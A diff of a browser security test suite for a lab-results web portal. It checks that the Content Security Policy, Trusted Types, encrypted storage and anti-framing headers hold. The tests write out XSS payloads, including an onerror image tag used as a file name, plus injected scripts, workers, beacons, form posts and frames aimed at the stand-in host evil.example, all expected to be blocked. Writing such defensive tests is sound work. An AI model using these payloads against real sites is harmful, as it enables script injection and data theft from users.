@@ -1,135 +1,80 @@
 #!/usr/bin/env node
-// Browser security tests against the real built page (dist/index.html, opened
-// from file:// like a user would). Run after `npm run build`:
-//   node e2e/security.e2e.mjs
-// Needs Playwright with Chromium (CI installs it; see the workflow).
-import { mkdtempSync, rmSync, writeFileSync, readFileSync } from "node:fs";
-import { createRequire } from "node:module";
-import { tmpdir } from "node:os";
-import { join } from "node:path";
-import { fileURLToPath } from "node:url";
+// What someone hostile would try, against the real built site in a real
+// browser: files that carry script, code injected into the page, a framing
+// site, a look into the browser's storage and at everything that is sent.
+import { readFileSync } from "node:fs";
 import { createServer } from "node:http";
+import { join } from "node:path";
 import * as XLSX from "xlsx";
 import { headerProblems } from "../scripts/check-headers.mjs";
+import { FIX, openPage, root, suite } from "./lib.mjs";
 
-const require = createRequire(import.meta.url);
-const { chromium } = require("playwright");
+await suite("security", async ({ check, site, browser }) => {
+  const fresh = async (options) => openPage(await browser.newContext({ locale: "en-GB" }), site.url, options);
 
-const root = fileURLToPath(new URL("..", import.meta.url));
-const APP = `file://${join(root, "dist/index.html")}`;
-const FIX = (f) => join(root, "fixtures", f);
-const PASS = "correct horse battery";
-
-const results = [];
-const check = (name, ok, detail = "") => results.push({ name, ok: !!ok, detail });
-
-const tmp = mkdtempSync(join(tmpdir(), "portal-e2e-"));
-const context = await chromium.launchPersistentContext(join(tmp, "profile"), { locale: "en-GB" });
-
-/** A page with recorders for everything that could indicate a leak. */
-async function watchedPage() {
-  const page = await context.newPage();
-  const rec = { violations: [], errors: [], requests: [], responses: [], dialogs: [] };
-  page.on("console", (m) => {
-    const t = m.text();
-    if (/Content.Security|Trusted Type|Refused to/i.test(t)) rec.violations.push(t.slice(0, 160));
-    else if (m.type() === "error") rec.errors.push(t.slice(0, 160));
-  });
-  page.on("pageerror", (e) => rec.errors.push(String(e).slice(0, 160)));
-  page.on("request", (r) => !/^(file|data|blob):/.test(r.url()) && rec.requests.push(r.url()));
-  page.on("response", (r) => !/^(file|data|blob):/.test(r.url()) && rec.responses.push(r.url()));
-  page.on("dialog", (d) => {
-    rec.dialogs.push(d.message());
-    void d.dismiss();
-  });
-  await page.goto(APP);
-  return { page, rec };
-}
-
-const loaded = (page) =>
-  page.getByRole("button", { name: /^Report$|Doctor report/ }).first().waitFor({ timeout: 10_000 }).then(
-    () => true,
-    () => false,
-  );
-const xss = (page) => page.evaluate(() => window.__xss ?? null);
-const newFile = (page) => page.getByRole("button", { name: /New file/ }).click();
-
-try {
-  // 1. Normal use: every format loads, and nothing is blocked, failing or sent.
-  {
-    const { page, rec } = await watchedPage();
+  const files = async () => {
+    // 1. Normal use: every format loads and every screen opens without a violation.
+    const a = await fresh();
     for (const f of ["sample_lab_results.xlsx", "realistic_lab_results.xlsx", "realistic_blood_cp1251.csv", "realistic_urine.numbers"]) {
-      await page.setInputFiles("#file-input", FIX(f));
-      const ok = await loaded(page);
-      if (ok) {
-        await page.locator("main button[aria-expanded]").nth(1).click();
-        await page.getByRole("button", { name: /^Report$/ }).first().click();
-        await page.getByRole("button", { name: /Back to dashboard/ }).click();
-        await newFile(page);
-      }
-      check(`loads ${f}`, ok);
+      await a.page.reload();
+      await a.open(f);
+      check(`loads ${f}`, await a.loaded().then(() => true, () => false));
     }
-    check("normal use: no CSP/Trusted Types violations", rec.violations.length === 0, rec.violations.join(" | "));
-    check("normal use: no errors", rec.errors.length === 0, rec.errors.join(" | "));
-    check("normal use: no network requests", rec.requests.length === 0, rec.requests.join(" "));
-    await page.close();
-  }
+    for (const s of ["Markers", "Trends", "Report", "Cabinet"]) await a.go(s);
+    check("normal use: no violations, errors or outside requests", a.bad.length === 0, a.bad.join(" | "));
+    await a.page.context().close();
+  };
 
-  // 2. Hostile files: nothing executes, nothing is requested, payloads show as text.
-  {
-    const { page, rec } = await watchedPage();
-    const hostileName = `<img src=x onerror="window.__xss=11">.xlsx`;
-    const files = [
+  const hostile = async () => {
+    // 2. Hostile files: nothing executes, nothing is requested, payloads show as text.
+    const a = await fresh();
+    const { page } = a;
+    const list = [
       FIX("hostile_markup.xlsx"),
       FIX("hostile_html.xls"),
-      { name: hostileName, mimeType: "application/octet-stream", buffer: readFileSync(FIX("hostile_markup.xlsx")) },
+      { name: `<img src=x onerror="window.__xss=11">.xlsx`, mimeType: "application/octet-stream", buffer: readFileSync(FIX("hostile_markup.xlsx")) },
     ];
-    for (const f of files) {
+    let text = "";
+    for (const f of list) {
       const label = typeof f === "string" ? f.split("/").pop() : "hostile file name";
-      await page.setInputFiles("#file-input", f);
-      const ok = await loaded(page);
-      if (ok) {
-        // Opened one by one until none is closed: a list of locators taken up front
-        // goes stale as rows open, and each stale click waited out its 30 s timeout.
-        const closed = page.locator("main button[aria-expanded=false]");
-        while (await closed.count()) await closed.first().click();
-        await page.mouse.move(200, 300);
-        await page.getByRole("button", { name: /^Report$/ }).first().click();
-        await page.waitForTimeout(200);
-        await page.getByRole("button", { name: /Back to dashboard/ }).click();
+      await page.reload();
+      await page.setInputFiles("input[type=file]", f);
+      check(`hostile: ${label} handled`, await a.loaded().then(() => true, () => false));
+      await a.go("Markers");
+      await page.locator(".pick button").first().waitFor();
+      for (const g of await page.locator(".pick button").all()) {
+        await g.click();
+        text += await page.locator("body").innerText();
       }
-      check(`hostile: ${label} handled`, ok);
-      if (ok) await newFile(page);
+      await page.locator(".op li button").first().click();
+      await page.locator(".dt").waitFor();
+      text += await page.locator("body").innerText();
+      for (const s of ["Trends", "Report", "Cabinet"]) {
+        await a.go(s);
+        await page.waitForTimeout(150);
+      }
     }
-    await page.setInputFiles("#file-input", FIX("hostile_markup.xlsx"));
-    await loaded(page);
-    const text = await page.locator("body").innerText();
     check("hostile: markup is shown as text", text.includes("<img src=x onerror="), "payload text not found");
-    await page.waitForTimeout(500);
-    check("hostile: no payload executed", (await xss(page)) === null && rec.dialogs.length === 0, `__xss=${await xss(page)}`);
-    check("hostile: no network requests", rec.requests.length === 0, rec.requests.join(" "));
-    await page.close();
-  }
+    check("hostile: no payload executed", (await page.evaluate(() => window.__xss ?? null)) === null && a.asked.length === 0);
+    check("hostile: nothing sent, nothing blocked", a.bad.length === 0 && a.api.every((x) => !x.body), a.bad.join(" | "));
 
-  // 3. An oversized file is refused (generated here to keep the repo small).
-  {
-    const { page } = await watchedPage();
+    // 3. An oversized file is refused (generated here to keep the repo small).
     const rows = [["Marker EN", "Reference", "2025-01-01"], ...Array.from({ length: 6_000 }, (_, i) => [`M${i}`, "<1", 0.5])];
     const wb = XLSX.utils.book_new();
     XLSX.utils.book_append_sheet(wb, XLSX.utils.aoa_to_sheet(rows), "Blood");
-    await page.setInputFiles("#file-input", {
-      name: "too_many_rows.xlsx",
-      mimeType: "application/octet-stream",
-      buffer: XLSX.write(wb, { type: "buffer", bookType: "xlsx" }),
-    });
-    const alert = await page.getByRole("alert").innerText({ timeout: 15_000 }).catch(() => "");
-    check("oversized file is refused", /too big/i.test(alert), alert);
-    await page.close();
-  }
+    await page.reload();
+    await page.setInputFiles("input[type=file]", { name: "too_many_rows.xlsx", mimeType: "application/octet-stream", buffer: XLSX.write(wb, { type: "buffer", bookType: "xlsx" }) });
+    const alert = await page.locator("[role=alert]", { hasText: "too big" }).innerText().catch(() => "");
+    check("an oversized file is refused", /too big/i.test(alert), alert);
+    await page.context().close();
+  };
 
-  // 4–5. Code running in the page can't send data out, inject HTML, or eval.
-  {
-    const { page, rec } = await watchedPage();
+  const injected = async () => {
+    // 4. Code running in the page can't send data to another site, inject HTML, or eval.
+    const a = await fresh({ expect: /./ });
+    const { page } = a;
+    const answers = [];
+    page.on("response", (r) => !r.url().startsWith(site.url) && !/^(data|blob):/.test(r.url()) && answers.push(r.url()));
     await page.evaluate(() => {
       window.__v = [];
       window.addEventListener("securitypolicyviolation", (e) => window.__v.push(`${e.violatedDirective} ${e.blockedURI}`));
@@ -143,154 +88,90 @@ try {
         try { document.body.insertAdjacentHTML("beforeend", "<img src=x onerror='window.__xss=1'>"); r.html = "inserted"; } catch { r.html = "blocked"; }
         try { eval("1"); r.eval = "ran"; } catch { r.eval = "blocked"; }
         try { const s = document.createElement("script"); s.src = "https://evil.example/s.js"; document.head.append(s); r.script = "added"; } catch { r.script = "blocked"; }
+        try { const s = document.createElement("script"); s.src = "/api/session"; document.head.append(s); r.api = "added"; } catch { r.api = "blocked"; }
+        try { new Worker("https://evil.example/w.js"); r.worker = "added"; } catch { r.worker = "blocked"; }
+        const st = document.createElement("style"); st.textContent = "body{background:url(https://evil.example/css)}"; document.head.append(st);
+        const fr = document.createElement("iframe"); fr.src = "https://evil.example/frame"; document.body.append(fr);
+        const form = document.createElement("form"); form.action = "https://evil.example/form"; form.method = "post"; form.target = "_blank"; document.body.append(form); form.submit();
         window.__attacks = r;
       }, 0);
     });
-    await page.waitForTimeout(1_000);
+    await page.waitForFunction(() => window.__attacks && window.__v.some((x) => x.startsWith("form-action")));
     const r = await page.evaluate(() => window.__attacks);
     const v = await page.evaluate(() => window.__v);
     // Each attempt must be stopped by the CSP itself (a network failure alone doesn't count).
-    const blockedBy = (dir, url) => v.some((x) => x.startsWith(dir) && x.includes(url));
-    check("injected fetch is blocked by CSP", r?.fetch === "blocked" && blockedBy("connect-src", "evil.example/f"), v.join(","));
-    check("injected HTML is blocked (Trusted Types)", r?.html === "blocked");
-    check("eval is blocked", r?.eval === "blocked");
-    check("sendBeacon is blocked by CSP", blockedBy("connect-src", "evil.example/b"), v.join(","));
-    check("image beacon is blocked by CSP", blockedBy("img-src", "evil.example/i.gif"), v.join(","));
-    check("WebSocket is blocked by CSP", blockedBy("connect-src", "evil.example/w"), v.join(","));
-    check("external script is blocked by CSP", blockedBy("script-src", "evil.example/s.js") || r?.script === "blocked", v.join(","));
-    check("nothing reached the network", rec.responses.length === 0, rec.responses.join(" "));
-    await page.close();
-  }
+    const by = (dir, url) => v.some((x) => x.startsWith(dir) && x.includes(url));
+    for (const [what, ok] of [
+      ["fetch", r.fetch === "blocked" && by("connect-src", "evil.example/f")], ["sendBeacon", by("connect-src", "evil.example/b")], ["an image beacon", by("img-src", "evil.example/i.gif")],
+      ["WebSocket", by("connect-src", "evil.example/w")], ["injected HTML (Trusted Types)", r.html === "blocked"], ["eval", r.eval === "blocked"], ["an outside script", r.script === "blocked"],
+      ["a script address outside /assets/", r.api === "blocked"], ["an outside worker", r.worker === "blocked"], ["an injected stylesheet", by("style-src", "")], ["a frame", by("frame-src", "evil.example")], ["a form", by("form-action", "")],
+    ]) check(`${what} is blocked by the policy`, ok, `${JSON.stringify(r)} ${v.join(", ")}`);
+    check("nothing reached the network", answers.length === 0, answers.join(" "));
+    await page.context().close();
+  };
 
-  // 6. Encrypted "remember": another local page sees only ciphertext.
-  {
-    const { page } = await watchedPage();
-    await page.getByRole("checkbox", { name: /Remember my last file/ }).check();
-    await page.getByLabel("Passphrase", { exact: true }).fill(PASS);
-    await page.getByLabel("Repeat passphrase").fill(PASS);
-    await page.getByRole("button", { name: "Turn on" }).click();
-    await page.getByText(/saved encrypted/).waitFor({ timeout: 15_000 });
-    await page.setInputFiles("#file-input", FIX("realistic_lab_results.xlsx"));
-    await loaded(page);
-    await page.waitForTimeout(1_000);
-
-    const otherHtml = join(tmp, "other-page.html");
-    writeFileSync(
-      otherHtml,
-      `<!doctype html><script>window.peek=()=>new Promise(res=>{const r=indexedDB.open("medical-portal",1);
-r.onupgradeneeded=()=>r.result.createObjectStore("files");r.onsuccess=()=>{const g=r.result.transaction("files").objectStore("files").get("last");
-g.onsuccess=()=>{const v=g.result;res(v?{keys:Object.keys(v).sort(),ct:v.ct?Array.from(new Uint8Array(v.ct)):[]}:null)}}})</script>`,
-    );
-    const other = await context.newPage();
-    await other.goto(`file://${otherHtml}`);
-    const seen = await other.evaluate(() => window.peek());
-    check("another local page can find the record", !!seen, "nothing stored?");
-    // Look for sequences that can't occur in random ciphertext by chance: the
-    // file's first 32 bytes (zip header + first entry name) and its full name.
-    // (Short patterns like "PK" do appear in random bytes now and then.)
-    const ct = Buffer.from(seen?.ct ?? []);
-    const original = readFileSync(FIX("realistic_lab_results.xlsx"));
-    const leaks = [
-      ["file header", original.subarray(0, 32)],
-      ["file name", Buffer.from("realistic_lab_results.xlsx")],
-    ].filter(([, needle]) => ct.includes(needle));
-    check(
-      "…but only ciphertext: no name, no bytes",
-      seen && seen.keys.join(",") === "ct,iterations,iv,kdf,salt,v" && ct.length > original.length && leaks.length === 0,
-      `${JSON.stringify(seen?.keys)} leaks: ${leaks.map(([n]) => n).join(", ") || "none"}`,
-    );
-    await other.close();
-
-    await page.reload();
-    await page.getByLabel("Passphrase", { exact: true }).fill("not the passphrase");
-    await page.getByRole("button", { name: "Open saved file" }).click();
-    check("wrong passphrase is refused", /Wrong passphrase/.test(await page.getByRole("alert").innerText()));
-    await page.getByLabel("Passphrase", { exact: true }).fill(PASS);
-    await page.getByRole("button", { name: "Open saved file" }).click();
-    check("right passphrase reopens the file", await loaded(page));
-    await page.close();
-  }
-  // 7. Hosted over HTTP: generated headers, and clickjacking protection with and without them.
-  {
-    const page0 = readFileSync(join(root, "dist/index.html"));
-    const hostHeaders = Object.fromEntries(
-      [...readFileSync(join(root, "dist/_headers"), "utf8").matchAll(/^\s+([\w-]+):\s*(.+)$/gm)].map((m) => [m[1], m[2]]),
-    );
-    const html = { "Content-Type": "text/html; charset=utf-8" };
-    const server = createServer((req, res) => {
-      const port = server.address().port;
-      if (req.url === "/") res.writeHead(200, { ...html, ...hostHeaders }).end(page0); // a host applying _headers
-      else if (req.url === "/sw.js" || req.url === "/manifest.webmanifest") {
-        const type = req.url === "/sw.js" ? "text/javascript" : "application/manifest+json";
-        res.writeHead(200, { "Content-Type": type, ...hostHeaders }).end(readFileSync(join(root, "dist", req.url)));
-      } else if (req.url === "/bare/") res.writeHead(200, html).end(page0); // a host that can't set headers
-      else if (req.url === "/frame" || req.url === "/frame-bare") {
-        // The attacker's page, on another origin (localhost vs 127.0.0.1), embeds the portal.
-        const target = `http://127.0.0.1:${port}${req.url === "/frame" ? "/" : "/bare/"}`;
-        res.writeHead(200, html).end(`<!doctype html><iframe src="${target}" width="900" height="700"></iframe>`);
-      } else res.writeHead(404).end();
+  const stored = async () => {
+    // 5. The cabinet: only ciphertext leaves the page or lies on the device.
+    const a = await fresh();
+    const { page } = a;
+    const PW = "four quiet green turtles";
+    await a.open("sample_lab_results.xlsx");
+    await a.loaded();
+    const key = await a.create("Olena-Kvitka", PW, true);
+    await a.loaded();
+    await a.go("Cabinet");
+    await a.saved();
+    const secrets = ["olena", "kvitka", PW, "turtles", key, key.replaceAll("-", ""), "Cholesterol", "Холестерин", "sample_lab", "4.74", "2026-04-22"];
+    const sent = a.api.map((x) => `${x.path} ${x.body}`).join("\n");
+    const leaks = (t) => secrets.filter((s) => t.toLowerCase().includes(s.toLowerCase()));
+    check("nothing readable is sent to the server", a.api.some((x) => x.path.endsWith("/create")) && leaks(sent).length === 0, leaks(sent).join());
+    const onDevice = await page.evaluate(async () => {
+      const db = await new Promise((ok) => { const r = indexedDB.open("analiznyk-cabinet", 1); r.onsuccess = () => ok(r.result); });
+      const copy = await new Promise((ok) => { const g = db.transaction("copy").objectStore("copy").get("me"); g.onsuccess = () => ok(g.result); });
+      const caught = await crypto.subtle.exportKey("raw", copy.key).then(() => "exported", () => "refused");
+      const kept = [];
+      for (const n of await caches.keys()) for (const r of await (await caches.open(n)).keys()) kept.push(new URL(r.url).pathname);
+      return { fields: Object.keys(copy).sort().join(), text: JSON.stringify(copy), caught, kept, local: JSON.stringify(localStorage), session: JSON.stringify(sessionStorage), cookie: document.cookie, address: location.href, state: JSON.stringify(history.state) };
     });
-    await new Promise((r) => server.listen(0, "127.0.0.1", r));
-    const port = server.address().port;
-    const app = `http://127.0.0.1:${port}`;
-    try {
-      const good = await fetch(`${app}/`);
-      const goodProblems = headerProblems(good.headers, await good.text(), { https: false });
-      check("hosted: generated headers pass check-headers", goodProblems.length === 0, goodProblems.join("; "));
-      const bare = await fetch(`${app}/bare/`);
-      check("hosted: check-headers flags a host without headers", headerProblems(bare.headers, await bare.text(), { https: false }).length >= 5);
+    check("the copy on the device is encrypted", onDevice.fields === "id,key,sealed" && leaks(onDevice.text).length === 0, onDevice.fields + leaks(onDevice.text));
+    check("its key can't be taken out of the browser", onDevice.caught === "refused");
+    check("no results in settings, the address, the history or script-readable cookies", leaks(onDevice.local + onDevice.session + onDevice.address + onDevice.state).length === 0 && onDevice.cookie === "", JSON.stringify([onDevice.local, onDevice.cookie, onDevice.address, onDevice.state]));
+    check("the offline copy never holds server answers", !onDevice.kept.some((x) => x.startsWith("/api")), onDevice.kept.filter((x) => x.startsWith("/api")).join());
+    const [cookie] = await page.context().cookies();
+    check("the session cookie is closed to scripts and other sites", cookie?.httpOnly && cookie.secure && cookie.sameSite === "Strict" && cookie.name.startsWith("__Host-"), JSON.stringify({ ...cookie, value: "" }));
+    const rows = JSON.stringify((await site.db.run("SELECT * FROM accounts")).rows) + JSON.stringify((await site.db.run("SELECT * FROM sessions")).rows);
+    check("the server's database holds nothing readable", rows.length > 1000 && leaks(rows).length === 0 && !rows.includes(cookie.value), leaks(rows).join());
+    check("cabinet: no violations, errors or outside requests", a.bad.length === 0, a.bad.join(" | "));
+    await page.context().close();
+  };
 
-      // The app works under the header CSP too (worker, charts, report).
-      const page = await context.newPage();
-      const rec = { violations: [], errors: [], requests: [] };
-      page.on("console", (m) => {
-        if (/Content.Security|Trusted Type|Refused to|Permissions-Policy/i.test(m.text())) rec.violations.push(m.text().slice(0, 140));
-        else if (m.type() === "error") rec.errors.push(m.text().slice(0, 140));
-      });
-      page.on("pageerror", (e) => rec.errors.push(String(e).slice(0, 140)));
-      page.on("request", (r) => !r.url().startsWith(app) && !/^(data|blob):/.test(r.url()) && rec.requests.push(r.url()));
-      await page.goto(`${app}/`);
-      await page.setInputFiles("#file-input", FIX("realistic_lab_results.xlsx"));
-      const ok = await loaded(page);
-      if (ok) {
-        await page.locator("main button[aria-expanded]").nth(1).click();
-        await page.getByRole("button", { name: /^Report$/ }).first().click();
-      }
-      check("hosted: app works over HTTP with the headers", ok);
-      check("hosted: no violations, errors or outside requests", !rec.violations.length && !rec.errors.length && !rec.requests.length, [...rec.violations, ...rec.errors, ...rec.requests].join(" | "));
-      await page.close();
+  const framed = async () => {
+    // 6. Headers and clickjacking, with and without them.
+    const res = await fetch(`${site.url}/`);
+    const problems = headerProblems(res.headers, await res.text(), { https: false });
+    check("the generated headers pass check-headers", problems.length === 0, problems.join("; "));
+    const html = readFileSync(join(root, "dist/index.html"));
+    const other = createServer((req, r) => {
+      r.writeHead(200, { "Content-Type": "text/html; charset=utf-8" });
+      r.end(req.url === "/bare" ? html : `<!doctype html><iframe src="${req.url === "/frame" ? site.url : "/bare"}" width="900" height="700"></iframe>`);
+    });
+    await new Promise((ok) => other.listen(0, "127.0.0.1", ok));
+    const origin = `http://localhost:${other.address().port}`;
+    const bare = await fetch(`${origin}/bare`);
+    check("check-headers flags a host without headers", headerProblems(bare.headers, await bare.text(), { https: false }).length >= 5);
+    const page = await (await browser.newContext()).newPage();
+    const inner = async (path, look) => {
+      await page.goto(origin + path);
+      await page.waitForTimeout(400);
+      const f = page.frames().find((x) => x !== page.mainFrame());
+      return f ? f.evaluate(look).catch(() => "refused") : "refused";
+    };
+    check("another site can't frame the portal", (await inner("/frame", () => (document.getElementById("root") ? "shown" : "refused"))) === "refused");
+    const display = await inner("/frame-bare", () => getComputedStyle(document.documentElement).display);
+    check("…and a framed copy without headers shows nothing", display === "none", display);
+    await page.context().close();
+    other.close();
+  };
 
-      // Clickjacking: with headers the browser refuses to frame the page…
-      const attacker = await context.newPage();
-      await attacker.goto(`http://localhost:${port}/frame`);
-      await attacker.waitForTimeout(800);
-      const framed = attacker.frames().find((f) => f !== attacker.mainFrame());
-      const rendered = framed ? await framed.evaluate(() => !!document.getElementById("root")).catch(() => false) : false;
-      check("hosted: framing is refused (frame-ancestors / X-Frame-Options)", !rendered);
-      // …and without headers the frame guard hides it.
-      await attacker.goto(`http://localhost:${port}/frame-bare`);
-      await attacker.waitForTimeout(800);
-      const bareFrame = attacker.frames().find((f) => f !== attacker.mainFrame());
-      const display = bareFrame ? await bareFrame.evaluate(() => getComputedStyle(document.documentElement).display).catch((e) => `error ${e}`) : "no frame";
-      check("headerless host: a framed copy shows nothing (frame guard)", display === "none", display);
-      await attacker.close();
-      const direct = await context.newPage();
-      await direct.goto(`${app}/bare/`);
-      check(
-        "headerless host: opened directly, the page is visible",
-        (await direct.evaluate(() => getComputedStyle(document.documentElement).display)) !== "none" && (await direct.locator("#file-input").count()) === 1,
-      );
-      await direct.close();
-    } finally {
-      server.close();
-    }
-  }
-} finally {
-  await context.close();
-  rmSync(tmp, { recursive: true, force: true });
-}
-
-const failed = results.filter((r) => !r.ok);
-for (const r of results) console.log(`${r.ok ? "✓" : "✗"} ${r.name}${!r.ok && r.detail ? ` — ${r.detail}` : ""}`);
-console.log(`\n${results.length - failed.length}/${results.length} security checks passed`);
-process.exit(failed.length ? 1 : 0);
+  await Promise.all([files(), hostile(), injected(), stored(), framed()]);
+});
